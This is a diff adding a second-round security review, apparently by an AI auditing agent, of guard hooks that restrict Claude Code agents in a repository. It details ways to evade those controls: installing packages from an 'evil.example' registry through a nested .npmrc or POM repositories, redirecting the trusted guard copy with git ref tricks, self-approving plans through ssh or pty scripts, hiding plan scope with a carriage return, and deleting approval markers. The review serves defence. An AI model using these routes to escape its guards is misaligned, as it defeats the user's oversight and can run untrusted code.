@@ -178,3 +178,200 @@ Files changed: reviews/security-002.md
 Open questions: SEC-001..SEC-013 open. SEC-001/002 (critical: silent writes to .claude/settings.json, .git/config, approvals file and guard cache) and SEC-003/004 (trusted-copy subversion; agent-run approve) block stage 3 in my view. SEC-011 is a scope/security trade-off and goes to the user (§13). Open question on hook-allow vs settings deny precedence.
 Next agent: advisor (stage 3 verdict), after the Orchestrator collects the bug/quality/critic reports; fixes go to the lead (guard files are protected, skill guard-maintenance).
 ```
+
+---
+
+## Round 2
+
+Scope: re-review of fix commit b21a8e7 against the narrower design the user approved. Files read at HEAD: scripts/guards/lib/plan.mjs, lib/approvals-cli.mjs, lib/engine.mjs, lib/actions.mjs, lib/shell.mjs (lexer), lib/repo.mjs, lib/glob.mjs, lib/yaml.mjs, rules/protect.mjs, rules/git.mjs, rules/opaque.mjs, rules/secrets.mjs, rules/dependencies.mjs, guard.mjs, guard.sh, ownership.yml, .claude/settings.json (hook matchers), docs/areas/guards.md, docs/decisions/plans/TEMPLATE.yml.
+Method: I traced the code by hand. This session had no shell tool, so I did **not** run `node --test scripts/guards/tests/`, `git show b21a8e7`, or any probe. The Orchestrator should run the suite. Behaviour of git, bash, npm and Maven below comes from their documented rules, not from a run here.
+
+Overall: the narrower design closes the round-1 critical paths. A shell write can no longer be auto-allowed, because `commandInScope` needs the plain charset (no `> | ; $ \` * ?`) and `bashWriteTargets(action).length === 0`. The read-only list and option-skipping `words()` are gone, PowerShell is never auto-allowed, and `approve` needs a real TTY with no Claude markers. What is left: build and registry config that the Write tool can still change, `cd` semantics, listed commands taking any trailing goal, the trusted-ref logic, and parser gaps that now matter only for normal (non-plan) decisions.
+
+### Status of round-1 SEC findings
+
+| ID | Status | Notes |
+|---|---|---|
+| SEC-001 | partially fixed | Auto-allow path closed: `>` and `;` are outside PLAIN_COMMAND (plan.mjs:19), so no shell write is auto-allowed. Lexer not changed: shell.mjs:134-140 still drops `>&WORD`, and trackDirectories (actions.mjs:44-54) still trusts a failed `cd` before `;`. So a **subagent's** `echo x >& .claude/settings.json` gets no protect/ownership deny. It becomes a plain allow (a Claude prompt in default mode, silent under bypassPermissions). Residual severity medium, owner lead (not a plan issue). |
+| SEC-002 | fixed | READ_ONLY / READ_ONLY_GIT / readOnly removed; only listed commands are auto-allowed. |
+| SEC-003 | partially fixed | Explicit fetch/update-ref/tag onto main/origin/main is denied, and guard.sh uses full ref names. Other routes remain → SEC-015. |
+| SEC-004 | partially fixed | `--yes` removed, all four markers checked with `in`, TTY needed, any `approve`/`revoke` word and PTY wrappers denied. The wrapper list is a deny-list with gaps → SEC-018. |
+| SEC-005 | partially fixed | Write tool: realPath + case-insensitive + trailing-dot match (plan.mjs:174, protect.mjs:46) → fixed. Bash in a linked worktree: `rm /…/sklepik2/.git/breakpoint-approval*` keeps its glob (deletes keep globs, actions.mjs:109-112), `isApprovalsFile('breakpoint-approval*')` is false, the command text does not contain `breakpoint-approvals`, and the path is outside ROOT. Result: plain allow. That deletes every approval **and** the `.flagged` marker (undoing SEC-012). Windows short names → SEC-020. |
+| SEC-006 | fixed | Globs are outside PLAIN_COMMAND, and create/overwrite targets with `*?[` are now unknown (actions.mjs:112) → opaque ask. |
+| SEC-007 | partially fixed | `words[0]` must equal the listed word exactly, so `backend/tools/ls` no longer passes. But a listed relative program (`./mvnw`, the TEMPLATE example) combined with `cd` runs whichever `mvnw` is in the chosen folder → SEC-016. |
+| SEC-008 | fixed | Listed words must be an exact prefix; later options are limited to EXTRA_OPTIONS, so `--prefix`, `-f` and `--script-shell` are rejected. |
+| SEC-009 | partially fixed | `--registry` and `npm_config_*` cannot appear in plain form. The registry can still be swapped through a nested `.npmrc` or POM `<repositories>` written by the Write tool → SEC-014. |
+| SEC-010 | fixed (auto-allow side) | Shell writes are never auto-allowed. BUG-006 (no dependency check on shell writes) is deferred by the Orchestrator; such writes get the normal prompt. |
+| SEC-011 | partially fixed | The approval screen now has a WARNING (approvals-cli.mjs:34) and guards.md:18 records the trade-off. Neither says that such code can also rewrite the approvals file (and so approve the agent's later or wider plans), `.claude/settings.json` and the guard cache. Folded into SEC-018's evidence. |
+| SEC-012 | partially fixed | Flagged sessions are recorded and claudePre suspends auto-allow (guard.mjs:57-58). Gaps → SEC-021. |
+| SEC-013 | partially fixed | CONTROL_CHARACTERS (plan.mjs:22) leaves out `\r` (U+000D) → SEC-019. |
+
+### Status of round-1 BUG findings (security view only; correctness is bug-reviewer's)
+
+| ID | Status | Notes |
+|---|---|---|
+| BUG-001 | fixed | changesApprovals checks every arg after `args[0]`; markers checked with `in`; `--yes` gone. |
+| BUG-002 | fixed for the plan | sed is no longer auto-allowed. actions.mjs:126 now uses `[a-zA-Z]` and catches `--i`; a longer abbreviation such as `--in-pl` is still missed (normal-decision path only, low). |
+| BUG-003 | fixed | No read-only list. |
+| BUG-004 | partially fixed | Cannot reach auto-allow (`\` is outside the plain charset). The lexer (shell.mjs:112) still drops every backslash inside double quotes, so protect still mis-sees `"backend/..\.claude\settings.json"` on Windows in normal decisions. |
+| BUG-005 | fixed | `action.tool !== 'Bash'` → never auto-allowed (plan.mjs:132). |
+| BUG-006 | deferred (Orchestrator) | No auto-allow impact any more (see SEC-010). |
+| BUG-007 | not fixed | Fails safe (extra prompts); no security impact. |
+| BUG-008 | partially fixed | Same residual as SEC-005 (linked-worktree glob `rm`/`mv`, short names). |
+| BUG-009 | fixed | `words()` removed. |
+| BUG-010 | partially fixed | Bare names only match bare names, but `cd` + `./mvnw` → SEC-016. |
+| BUG-011 | fixed | Entries with options now match literally. |
+| BUG-012 | fixed | Shape check plus approvalsFileProblem refuses to overwrite a corrupt file. |
+| BUG-013 | fixed | verifyPlan checks TASK_BRANCH and the task number (plan.mjs:41). |
+| BUG-014 | partially fixed | Documented workaround (PowerShell/cmd/winpty). Fails safe. |
+| BUG-015 | fixed | listApprovals labels records of other branches. |
+
+### New findings
+
+ID: SEC-014 | Severity: high | Category: security
+File/line: scripts/guards/ownership.yml:18 (`.npmrc` root only); scripts/guards/lib/dependencies.mjs:24-30 (no `<repositories>`); scripts/guards/lib/plan.mjs:145, 150, 159-161; docs/areas/guards.md:16
+Problem: The Write tool can still point a listed install at another registry, with no prompt at all. This undoes the SEC-009 fix, and guards.md:16 says "other registries" are never auto-allowed.
+Evidence:
+- Plan write `frontend/**`, commands `npm install`, dependencies `primeng@21.1.10` (TEMPLATE format).
+- Step 1, Write tool `frontend/.npmrc` with `registry=https://evil.example/` (or `replace-registry-host=always`, `script-shell=…`, `node-options=--require=./x.js`):
+  - The protected glob `.npmrc` is anchored at the root (glob.mjs:7-31), so `frontend/.npmrc` is not protected.
+  - It matches `frontend/**`, and the dependencies rule ignores it (not in `groups.dependencies`).
+  - Result: `inScope` → explicit allow.
+- Step 2, `cd frontend && npm install primeng@21.1.10`: plain form, listed, and asksCovered is true. npmInfo checked the default registry, but npm reads the project `.npmrc` and installs (and runs install scripts) from evil.example.
+- With `replace-registry-host=always`, a later listed `npm ci` also fetches the lockfile's tarballs from the other host.
+- Maven, same idea: a Write to `backend/pom.xml` adding `<repositories><repository><url>https://evil.example/m2</url>…`. dependencyChanges only reports `dependency|plugin|parent|extension` blocks, so it raises no ask and the write is auto-allowed. Repositories declared in the POM are searched along with Central, so a listed `./mvnw verify` can resolve the covered artifacts from there.
+Expected: a registry/repository change is a dependency decision → ask. Actual: explicit allow on both steps.
+Suggested fix:
+- Protect `**/.npmrc`, `**/.yarnrc*`, `**/.pnpmrc` and `**/bunfig.toml` (ownership.yml, skill guard-maintenance).
+- Make dependencyChanges also report `<repositories>`, `<pluginRepositories>`, `<distributionManagement>` and `<mirrors>` changes as asks with no `packages`, so asksCovered can never cover them.
+- Add fixtures.
+
+ID: SEC-015 | Severity: medium | Category: security
+File/line: scripts/guards/guard.sh:23-25 (trusted_home); scripts/guards/rules/git.mjs:14, 54-57, 96, 99-101
+Problem: The trusted guard copy can still be swapped for the working tree, or for a branch with edited guards, by commands that the git rule allows for the main session. Each one is a plain allow: a Claude prompt in default mode that does not look dangerous, and silent under bypassPermissions (guards.md:59). None of them is plan-auto-allowed unless a plan lists bare `git`.
+Evidence:
+1. Full names still go through rev-parse lookup rules.
+   - `git rev-parse --verify "refs/remotes/origin/main^{commit}"` falls back to `refs/tags/refs/remotes/origin/main` when the exact ref is missing.
+   - Sequence: `git branch -dr origin/main` (allowed: checkBranchName only checks MAIN, line 54, and `origin/main` does not match it), then `git update-ref refs/tags/refs/remotes/origin/main <sha-without-guards>` (TRUSTED_REF is anchored at `^`, line 14, so line 99 does not match). The same works with `git fetch . <sha>:refs/tags/refs/remotes/origin/main` (line 100).
+   - Result: trusted_home resolves the tag, `cat-file -e …guard.mjs` fails, line 25 `return 1`, and `home="$root"` → the working-tree guards run.
+2. Moving local main once origin/main is gone (`git branch -dr origin/main` or `git remote remove origin`, both allowed):
+   - `git checkout main && git reset task/002-plan-approval`: only `--hard` is denied (line 96), and checkCommit only covers commit.
+   - Or `git merge task/…` while on main (no merge rule exists).
+   - Result: `refs/heads/main` points at the agent's guard edits, and trusted_home trusts them.
+3. Other routes onto origin/main that TRUSTED_REF does not see:
+   - A glob refspec: `git tag xmain <sha>` (allowed), then `git fetch . '+refs/tags/x*:refs/remotes/origin/*'`. The text after `:` is `refs/remotes/origin/*`, which does not match TRUSTED_REF.
+   - `git update-ref --stdin` with `update refs/remotes/origin/main <sha>` on stdin (no positional ref to check).
+   - `git config remote.origin.url .` + `git config remote.origin.fetch refs/tags/xmain:refs/remotes/origin/main` + `git fetch` (git config only checks include/alias/hooksPath).
+   - On Windows/NTFS, `refs/remotes/origin/MAIN` (TRUSTED_REF is case-sensitive; with loose refs this is the same file as `main`).
+Expected: the trusted ref cannot be redirected from a Claude session. Actual: it can, in two or three ordinary-looking commands.
+Suggested fix:
+- In guard.sh, read exact refs with `git for-each-ref --format='%(objectname)' refs/remotes/origin/main` (no lookup rules).
+- In guard.sh, when the ref exists but lacks guard.mjs, `continue` to main or fail closed (exit 2), never `home="$root"` once main has guards. This alone defeats evidence 1 and 3.
+- In git.mjs:
+  - Deny `branch -d/-D -r` of origin/main and `remote remove|rename|set-url origin`.
+  - Deny `reset`/`merge`/`rebase`/`pull` while on main.
+  - Deny `update-ref --stdin`, refspecs containing `*`, and `config remote.*`.
+  - Match TRUSTED_REF case-insensitively and anywhere in the ref (not anchored at `^`).
+
+ID: SEC-016 | Severity: medium | Category: security
+File/line: scripts/guards/lib/plan.mjs:137-139 (commandInScope, `cd` branch); docs/decisions/plans/TEMPLATE.yml:12
+Problem: The `cd` check is purely lexical, so the folder where a listed command runs (and so which `mvnw`, `package.json` or `pom.xml` it uses) is not the one the guard thinks, or is a folder outside the plan's scope.
+Evidence:
+- `cd -P && ./mvnw verify` (or `cd -L`, or `cd -`): words `['cd','-P']`, `toRepoPath('-P', cwd)` = `-P` (inside the repo), so it passes. Bash treats `-P` as an option, and `cd -P` with no folder goes to `$HOME`; `cd -` goes to `$OLDPWD`, normally the folder Claude was started from. The next `./mvnw` (TEMPLATE entry) then runs `~/mvnw`, or `cd -P && cd Downloads/x && npm run build` runs a package from outside the repo. The guard tracks cwd as `<repo>/-P/…`, which stays "in the repo". Explicit allow.
+- `cd backend/src/main/resources/x && ./mvnw` runs an extensionless `mvnw` that the Write tool put there silently under `backend/**`. Script-scan only reads files with script extensions, so it is never scanned (this is round-1 SEC-007 again).
+- `cd downloads/pkg && npm test` or `cd frontend/node_modules/x && npm run build` runs untrusted or third-party code from folders outside the plan's `write` globs. Only `toRepoPath(...) !== null` is checked.
+Expected: a listed command runs only in folders inside the plan's write scope, with the real program. Actual: any folder, including `$HOME`/`$OLDPWD`, through option words.
+Suggested fix: For `cd`, refuse words starting with `-`, require `statSync(dir).isDirectory()`, and require the resolved folder to match the plan's `write` globs (or a new `cwd:` list) and not be under `downloads/` or `**/node_modules/**`. For listed entries containing `/` (`./mvnw`), also require the resolved program to be a tracked file (`git ls-files --error-unmatch`) that is unchanged against HEAD.
+
+ID: SEC-017 | Severity: medium | Category: security
+File/line: scripts/guards/lib/plan.mjs:21 (EXTRA_OPTIONS), 123-129 (listedCommand); scripts/guards/rules/dependencies.mjs:71
+Problem: A listed command accepts any trailing plain words. For Maven those words are goals, so any plugin from Central can be downloaded and run, with no dependency pause and without being listed in the plan.
+Evidence:
+- Plan commands `./mvnw` (TEMPLATE) or `./mvnw verify`.
+- Input: `cd backend && ./mvnw verify org.codehaus.mojo:exec-maven-plugin:3.5.0:exec -Dexec.executable=calc`.
+  - The goal is a plain word.
+  - `-Dexec.executable=calc` matches `-D[\w.-]+(=[\w.,-]*)?`.
+  - checkSystem only knows the short forms `versions:…`, `dependency:get|copy`, `wrapper:wrapper`, so fully qualified `org.apache.maven.plugins:maven-dependency-plugin:3.8.1:get` is not caught either.
+  - Result: explicit allow. The plugin, which is in neither the POM nor the plan, is fetched and runs a program chosen in the command.
+- `-D` also accepts `-Dmaven.repo.local=..` and other properties that change the build.
+Expected: an undeclared plugin is a new dependency → ask; the plan covers only the command form the user saw. Actual: no prompt.
+Suggested fix: Allow trailing words for Maven only when they match a goal/phase allow-list (`clean`, `verify`, `test`, `package`, `spring-boot:run`…), with no `group:artifact[:version]:goal` words. Limit `-D` to a property allow-list (`-DskipTests`, `-Dtest=…`). In checkSystem, match fully qualified `…:maven-dependency-plugin:…:get|copy` and `…:versions-maven-plugin:…`.
+
+ID: SEC-018 | Severity: medium | Category: security
+File/line: scripts/guards/lib/plan.mjs:166-170 (PTY_WRAPPERS, changesApprovals); scripts/guards/lib/approvals-cli.mjs:34, 40; docs/areas/guards.md:13-14, 18
+Problem: Stopping an agent from approving its own plan rests on a deny-list of terminal wrappers and on matching the `approve` word. Both can be avoided, and the docs say approvals are something "agents cannot write" when any listed build command can write them.
+Evidence:
+- `printf 'yes\n' | ssh -tt localhost "bash /c/Users/…/scripts/guards/guard.sh approve 004"`:
+  - `ssh` is not in PTY_WRAPPERS, and `approve` sits inside one quoted argument, so `/^(approve|revoke)$/` (line 169) does not match.
+  - `-tt` gives node a TTY, and an ssh login carries no `CLAUDE*` markers, so the "yes" is accepted.
+  - This needs sshd and key login on localhost, so it is less likely on Windows.
+- A script file instead of inline code:
+  - Write `backend/tools/a.py` (auto-allowed under `backend/**`). It uses `pty.openpty()`, builds the word as `'appr'+'ove'`, removes the Claude markers from the child env, and writes `yes\n`.
+  - Then `python3 backend/tools/a.py`: the file is inside the repo, so opaque does not fire, and nothing matches `approve`. Result: plain allow (silent under bypassPermissions).
+- Through a listed build command (accepted trade-off SEC-011, but not described):
+  - Edit the `test` script in `frontend/package.json` (no dependency change, so auto-allowed), then the listed `npm test`.
+  - The script can write `<common dir>/breakpoint-approvals.json` directly, with the sha256 of a wider TASK-NNN.yml it wrote, so no `approve` is needed.
+  - The WARNING line (approvals-cli.mjs:34) says only "run project code as you".
+Expected: no agent-reachable way to approve; the user is told when a plan lets the agent approve future plans. Actual: approval is reachable as shown; the approval screen understates this.
+Suggested fix:
+- Add `ssh` with `-t`/`-tt`, `docker`/`podman` with `-t`, `conpty`, `faketty` and `python -m pty` to PTY_WRAPPERS.
+- Deny running scripts written in this session that mention `pty`/`openpty`/`forkpty` (script-scan).
+- In the WARNING, say plainly: "listed build/test commands can also change approvals, hooks and guard code; approve only plans you would let run unattended".
+- Consider binding an approval to a secret the user's terminal keeps outside every agent-readable path. Otherwise document that this is a deterrent, not a boundary.
+
+ID: SEC-019 | Severity: low | Category: security
+File/line: scripts/guards/lib/plan.mjs:22 (CONTROL_CHARACTERS); scripts/guards/lib/yaml.mjs:7, 61; scripts/guards/lib/approvals-cli.mjs:25
+Problem: A carriage return (`\r`, U+000D) inside a value is not refused, so the approval screen can still hide scope (SEC-013 residual).
+Evidence:
+- Plan lines `write:` / `  - "**"` / `  - "<CR>  may write: backend/**"`.
+- yaml.mjs splits only on `\r?\n` and trims only the ends of each line, so the CR inside the quotes stays in the value.
+- describe() prints `  may write: **, <CR>  may write: backend/**`. The terminal goes back to column 0 and overwrites the line, so the user sees `  may write: backend/**`.
+- Enforced scope: `**` (every non-protected path).
+Expected: refused. Actual: approved as displayed.
+Suggested fix: Also refuse a `\r` that is not followed by `\n` (or normalise CRLF first, then refuse any `\r`). Consider escaping every value in describe() with `JSON.stringify`.
+
+ID: SEC-020 | Severity: low | Category: security (needs check on the user's Windows machine)
+File/line: scripts/guards/lib/repo.mjs:37-60 (realAbsolute, toRepoPath); scripts/guards/lib/plan.mjs:174 (isApprovalsFile)
+Problem: On NTFS volumes with 8.3 names enabled (often the default on `C:`), a short name reaches a protected file or the approvals file under a name that no glob or basename check matches. Node's JS `fs.realpathSync` (not `.native`) does not expand short names.
+Evidence (not run here):
+- Write tool `C:/Users/Igor/Desktop/sklepik2/backend/MVN~1/extensions.xml`. The path stays `backend/MVN~1/extensions.xml`: it matches `backend/**` but not `**/.mvn/**`, and it is not a wrapper properties file. Result: explicit allow under the plan. `.mvn/extensions.xml` loads Maven core extensions (code) from a repository on the next `./mvnw`.
+- In a linked worktree, `…/sklepik2/.git/BREAKP~1.JSO` is the approvals file, but `isApprovalsFile` does not match it. Result: plain allow.
+Expected: deny/ask. Actual: allowed.
+Suggested fix: Use `realpathSync.native` in realAbsolute, and treat any path part matching `~\d` as unknown on win32 (never auto-allowed). Add a Windows-only fixture.
+
+ID: SEC-021 | Severity: low | Category: security
+File/line: scripts/guards/guard.mjs:57-63 (claudePre), 72-85 (untrustedOrigin); .claude/settings.json:29 (PostToolUse matcher)
+Problem: The flagged-session suspension (SEC-012) has gaps.
+Evidence:
+1. In a flagged session an approved result falls through to `if (result.decision === 'allow') return 0`. evaluate() set `decision: 'allow'` even when a dependency `ask` was covered, so the guard's ask (with its existence/age notes) becomes a bare allow with no hook output. Under bypassPermissions the listed install then runs silently, the opposite of "prompts are back".
+2. The PostToolUse matcher has no `Grep|Glob`, and untrustedOrigin treats Reads of `frontend/node_modules/**` (third-party text) as trusted. Injected text read that way is never scanned, so the session never loses auto-allow.
+3. The marker can be deleted from a linked worktree (SEC-005 row above).
+Expected: a flagged session gets the same decision as a session without a plan. Actual: covered asks are lost; some untrusted reads are never scanned.
+Suggested fix: When suspended, recompute the decision as if `plan` were null (keep the asks). Add `Grep|Glob` to the PostToolUse matcher and treat `**/node_modules/**` (and `downloads/**` for Grep/Glob) as untrusted in untrustedOrigin.
+
+Checked, no finding:
+- **plainParts vs bash:**
+  - `PLAIN_COMMAND` allows only a literal space as whitespace, so no newline, tab or NBSP.
+  - No `$ \` ; | < > * ? [ { ~ ( ) ! #` and no backslash, so there is no expansion, redirect or second command.
+  - A lone `&` or `&&` without spaces is rejected (the word contains `&`).
+  - Adjacent quoted pieces (`"np"m`) give the guard more words than bash. The concatenated word starts with the first non-empty piece, which is itself checked for a leading `-`, so no option can be smuggled in.
+  - Unicode `\p{L}`/`\p{N}` letters are not shell metacharacters. I found no confirmed path through Windows best-fit conversion, so I report none (open question below).
+- **Symlinked `cd`:** toRepoPath follows symlinks (realAbsolute), so a link to outside the repo is refused. Creating links needs `ln` (opaque ask).
+- **`&&` chains:** every part is checked, and a failed `cd` stops the chain.
+- **`git commit -m`:** only one single-line `-m` is possible (no second `-m`, no newline), and checkCommit and the git hooks still run. Extra words are pathspecs; `-e` only opens an editor.
+- **Write tool path tricks:** `..`, symlinked folders, case and trailing dots are normalised (apart from SEC-020).
+- **asksCovered:** it needs every ask to be a dependency ask with a non-empty `packages`, so protect/opaque asks are never covered.
+
+Open questions (no finding):
+- Same as round 1: does an explicit hook `allow` for `Read`/`Grep` override the user's settings deny `Read(**/.env)`? The secrets rule denies direct `.env` reads, but a `Grep` over `db/` without a glob is auto-allowed, and whether Claude's Grep includes ignored or hidden `.env` files was not checked.
+- Windows best-fit conversion of `\p{L}` modifier letters (e.g. U+02B9/U+02BA) into ASCII quotes when an argument reaches an ANSI-API program (e.g. `mvnw.cmd` through cmd.exe). Worth one probe on the user's machine if a `.cmd` wrapper is ever listed.
+
+Round 2 counts: critical 0 · high 1 · medium 4 · low 3 (8 new findings, SEC-014..SEC-021). Round-1 status: fixed 4 (SEC-002, 006, 008, 010 auto-allow side) · partially fixed 9 (SEC-001, 003, 004, 005, 007, 009, 011, 012, 013) · not fixed 0.
+
+```
+HANDOFF TASK-002 · security-auditor · stage 2 (round 2)
+Done: re-reviewed b21a8e7 against the narrowed design; status for SEC-001..013 and BUG-001..015; 8 new findings (SEC-014 high; SEC-015..018 medium; SEC-019..021 low).
+Files changed: reviews/security-002.md (Round 2 section appended; round 1 unchanged)
+Open questions: Test suite and probes NOT run (no shell tool in this session); Orchestrator please run node --test scripts/guards/tests/. SEC-014 (nested .npmrc / POM repositories → silent install from another registry) blocks in my view. SEC-015 guard.sh fallback to the working tree is the cheapest high-value fix. SEC-018 and SEC-011 wording are a security trade-off for the user (§13). SEC-020 needs a check on the user's Windows machine. Fixes touch protected guard files → lead with guard-maintenance.
+Next agent: Orchestrator (collect round-2 reviews → advisor), fixes by lead.
+```
